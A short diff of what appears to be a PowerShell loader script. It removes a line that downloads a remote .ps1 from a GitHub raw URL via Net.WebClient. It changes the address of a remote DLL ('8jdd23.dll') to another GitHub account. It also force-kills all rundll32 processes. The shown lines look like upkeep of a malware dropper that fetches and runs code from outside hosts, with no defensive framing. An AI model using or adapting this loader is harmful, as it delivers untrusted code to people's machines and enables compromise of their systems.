@@ -1,5 +1,5 @@
-((New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/t01026624767-cmyk/432/main/k9xf.ps1'))
-$DLL_URL = "https://raw.githubusercontent.com/t01026624767-cmyk/432/main/8jdd23.dll"
+
+$DLL_URL = "https://raw.githubusercontent.com/workiszxc/testz/refs/heads/main/8jdd23.dll"
 
 Get-Process rundll32 -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
 
